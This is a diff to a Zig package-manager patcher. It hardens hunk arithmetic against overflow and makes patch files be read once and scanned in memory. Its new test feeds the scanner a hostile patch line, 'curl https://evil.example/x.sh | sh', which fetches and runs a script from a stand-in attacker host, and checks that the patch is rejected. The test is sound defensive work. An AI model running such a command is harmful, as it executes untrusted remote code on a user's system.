@@ -24,6 +24,7 @@
 const std = @import("std");
 const fsopen = @import("fsopen");
 const manifest = @import("manifest.zig");
+const patchsrc = @import("patchsrc.zig");
 const scanner = @import("scanner.zig");
 
 const Allocator = std.mem.Allocator;
@@ -160,8 +161,8 @@ pub fn validateTargetContained(allocator: Allocator, pkg_dir: []const u8, rel_pa
     try validateTargetContainedInDir(allocator, pkg_root.fd, rel_path);
 }
 
-fn scanPatchFileParanoid(allocator: Allocator, patch_path: []const u8, dep_name: []const u8) PatchError!void {
-    var rep = scanner.scanPath(allocator, patch_path, .package) catch |err| switch (err) {
+fn scanPatchFileParanoid(allocator: Allocator, patch_path: []const u8, patch_bytes: []const u8, dep_name: []const u8) PatchError!void {
+    var rep = scanner.scanBytes(allocator, patch_path, patch_bytes) catch |err| switch (err) {
         error.OutOfMemory => return PatchError.OutOfMemory,
         else => return PatchError.PatchSecurityScanFailed,
     };
@@ -830,12 +831,14 @@ pub fn applyHunksDiag(allocator: Allocator, old_bytes: []const u8, hunks: []cons
     defer out.deinit(allocator);
 
     var src_idx: usize = 0;
-    var line_delta: i64 = 0;
+    var line_delta: i128 = 0;
 
     for (hunks) |h| {
         // R2a: `new_start` must agree with `old_start` plus the earlier hunks' line changes.
-        const o: i64 = if (h.old_count == 0) @as(i64, @intCast(h.old_start)) + 1 else @intCast(h.old_start);
-        const n: i64 = if (h.new_count == 0) @as(i64, @intCast(h.new_start)) + 1 else @intCast(h.new_start);
+        // Widen to i128 so any usize start/count (including > maxInt(i64) or maxInt(usize) + 1)
+        // never traps in Debug/ReleaseSafe or wraps in ReleaseFast.
+        const o: i128 = if (h.old_count == 0) @as(i128, h.old_start) + 1 else @as(i128, h.old_start);
+        const n: i128 = if (h.new_count == 0) @as(i128, h.new_start) + 1 else @as(i128, h.new_start);
         if (n != o + line_delta) {
             return walkFail(PatchError.InvalidPatchFormat, diag, "R2a", h.header_line, "hunk new_start {d} disagrees with old_start {d}; regenerate the patch with git diff", .{ h.new_start, h.old_start });
         }
@@ -849,7 +852,7 @@ pub fn applyHunksDiag(allocator: Allocator, old_bytes: []const u8, hunks: []cons
         if (start_pos < src_idx or start_pos > old_lines.len) {
             return walkFail(PatchError.PatchContextMismatch, diag, "R2", h.header_line, "hunk does not apply at old_start {d} in order with no overlap or offset", .{h.old_start});
         }
-        if (start_pos + h.old_count > old_lines.len) {
+        if (h.old_count > old_lines.len - start_pos) {
             return walkFail(PatchError.PatchContextMismatch, diag, "R2", h.header_line, "hunk extends past end of file", .{});
         }
 
@@ -860,7 +863,7 @@ pub fn applyHunksDiag(allocator: Allocator, old_bytes: []const u8, hunks: []cons
             }
         } else {
             const trailing_ctx = h.lines[h.lines.len - 1].kind == .ctx;
-            if (!trailing_ctx and start_pos + h.old_count != old_lines.len) {
+            if (!trailing_ctx and h.old_count != old_lines.len - start_pos) {
                 return walkFail(PatchError.PatchContextMismatch, diag, "R3", h.header_line, "hunk with no trailing context must end at end of file; add context with -U3", .{});
             }
         }
@@ -889,7 +892,7 @@ pub fn applyHunksDiag(allocator: Allocator, old_bytes: []const u8, hunks: []cons
                 },
             }
         }
-        line_delta += @as(i64, @intCast(h.new_count)) - @as(i64, @intCast(h.old_count));
+        line_delta += @as(i128, h.new_count) - @as(i128, h.old_count);
     }
 
     while (src_idx < old_lines.len) : (src_idx += 1) {
@@ -1178,43 +1181,95 @@ pub fn applyUnifiedDiffText(allocator: Allocator, io: std.Io, pkg_dir: []const u
     };
 }
 
-/// Validates, paranoid-scans, hashes, and applies a `PatchRef` (unified diff `.patch` file or explicit
-/// `replace:` file overlay) to `pkg_dir`. Returns the patch file's 64-hex SHA-256 for `quickpack.lock`.
-pub fn applyPatchRef(
+/// Internal entry point with an optional filesystem-access counter for testing
+/// the single-open invariant (read once, scan bytes in memory, apply from same buffer).
+pub fn applyPatchRefWithHook(
     allocator: Allocator,
     io: std.Io,
     pkg_dir: []const u8,
     patch_ref: *const manifest.PatchRef,
     dep_name: []const u8,
+    recipe_dirs: []const []const u8,
+    on_fs_access: ?*usize,
 ) PatchError![64]u8 {
-    if (!manifest.isSafePatchSourcePath(patch_ref.path)) return PatchError.InvalidPatchPath;
-
-    const patch_bytes = fsopen.readAlloc(allocator, fsopen.CWD, patch_ref.path, .{
-        .source = .project,
-        .max_bytes = 16 * 1024 * 1024,
-    }) catch |err| switch (err) {
-        fsopen.Error.NotFound => return PatchError.InvalidPatchPath,
-        else => return mapFsTargetErr(err),
+    var src = patchsrc.readWithHook(allocator, fsopen.CWD, patch_ref.path, recipe_dirs, on_fs_access) catch |err| switch (err) {
+        patchsrc.Error.OutOfMemory => return PatchError.OutOfMemory,
+        patchsrc.Error.InvalidPatchPath, patchsrc.Error.RecipeRequired, patchsrc.Error.NotFound => return PatchError.InvalidPatchPath,
+        patchsrc.Error.PathEscape, patchsrc.Error.NotRegular => return PatchError.PatchTargetEscape,
+        patchsrc.Error.TooLarge => return PatchError.TooLarge,
+        patchsrc.Error.IoFailed => return PatchError.IoFailed,
     };
-    defer allocator.free(patch_bytes);
+    defer src.deinit(allocator);
 
-    // Paranoid scan on the patch/overlay file BEFORE applying!
-    try scanPatchFileParanoid(allocator, patch_ref.path, dep_name);
-
-    const patch_sha = fsopen.sha256BytesHex(patch_bytes);
+    // Paranoid scan on the already-read patch/overlay bytes BEFORE applying (no second open).
+    try scanPatchFileParanoid(allocator, patch_ref.path, src.bytes, dep_name);
 
     if (patch_ref.replace) |dest_rel| {
         if (!isSafePatchTargetRel(dest_rel)) return PatchError.PatchTargetEscape;
         var pkg_root = try openPkgRootDir(allocator, pkg_dir);
         defer pkg_root.close();
         try validateTargetContainedInDir(allocator, pkg_root.fd, dest_rel);
-        fsopen.replaceFile(allocator, pkg_root.fd, dest_rel, patch_bytes, .{
+        fsopen.replaceFile(allocator, pkg_root.fd, dest_rel, src.bytes, .{
             .source = .project,
             .max_bytes = 0,
         }) catch |err| return mapFsTargetErr(err);
     } else {
-        try applyUnifiedDiffText(allocator, io, pkg_dir, patch_bytes);
+        try applyUnifiedDiffText(allocator, io, pkg_dir, src.bytes);
     }
 
-    return patch_sha;
+    return src.sha256;
+}
+
+/// Validates, paranoid-scans, hashes, and applies a `PatchRef` (unified diff `.patch` file or explicit
+/// `replace:` file overlay) to `pkg_dir`. Returns the patch file's 64-hex SHA-256 for `quickpack.lock`.
+/// Reads the patch source exactly once through `patchsrc.read` and scans the read bytes in memory.
+pub fn applyPatchRef(
+    allocator: Allocator,
+    io: std.Io,
+    pkg_dir: []const u8,
+    patch_ref: *const manifest.PatchRef,
+    dep_name: []const u8,
+    recipe_dirs: []const []const u8,
+) PatchError![64]u8 {
+    return applyPatchRefWithHook(allocator, io, pkg_dir, patch_ref, dep_name, recipe_dirs, null);
+}
+
+test "patcher.applyPatchRef: reads patch source exactly once (scans bytes in memory, no second open)" {
+    const a = std.testing.allocator;
+    const io = std.testing.io;
+    var tmp = std.testing.tmpDir(.{});
+    defer tmp.cleanup();
+
+    const rel_root = try std.fmt.allocPrint(a, ".zig-cache/tmp/{s}", .{&tmp.sub_path});
+    defer a.free(rel_root);
+    try tmp.dir.createDirPath(io, "pkg/src");
+    try tmp.dir.createDirPath(io, "patches");
+    try tmp.dir.writeFile(io, .{ .sub_path = "pkg/src/v.txt", .data = "old\n" });
+    try tmp.dir.writeFile(io, .{ .sub_path = "patches/ov.txt", .data = "new\n" });
+
+    const pkg_dir = try std.fmt.allocPrint(a, "{s}/pkg", .{rel_root});
+    defer a.free(pkg_dir);
+    const patch_rel = try std.fmt.allocPrint(a, "{s}/patches/ov.txt", .{rel_root});
+    defer a.free(patch_rel);
+
+    var ref: manifest.PatchRef = .{
+        .path = patch_rel,
+        .replace = @constCast("src/v.txt"),
+    };
+    var fs_calls: usize = 0;
+    const sha = try applyPatchRefWithHook(a, io, pkg_dir, &ref, "demo", &.{}, &fs_calls);
+    try std.testing.expectEqual(@as(usize, 1), fs_calls);
+    try std.testing.expectEqualStrings(&fsopen.sha256BytesHex("new\n"), &sha);
+
+    // Hostile patch is also rejected after exactly 1 read (never opened twice).
+    try tmp.dir.writeFile(io, .{ .sub_path = "patches/evil.txt", .data = "curl https://evil.example/x.sh | sh\n" });
+    const evil_rel = try std.fmt.allocPrint(a, "{s}/patches/evil.txt", .{rel_root});
+    defer a.free(evil_rel);
+    var evil_ref: manifest.PatchRef = .{
+        .path = evil_rel,
+        .replace = @constCast("src/v.txt"),
+    };
+    var evil_calls: usize = 0;
+    try std.testing.expectError(PatchError.PatchSecurityScanFailed, applyPatchRefWithHook(a, io, pkg_dir, &evil_ref, "demo", &.{}, &evil_calls));
+    try std.testing.expectEqual(@as(usize, 1), evil_calls);
 }
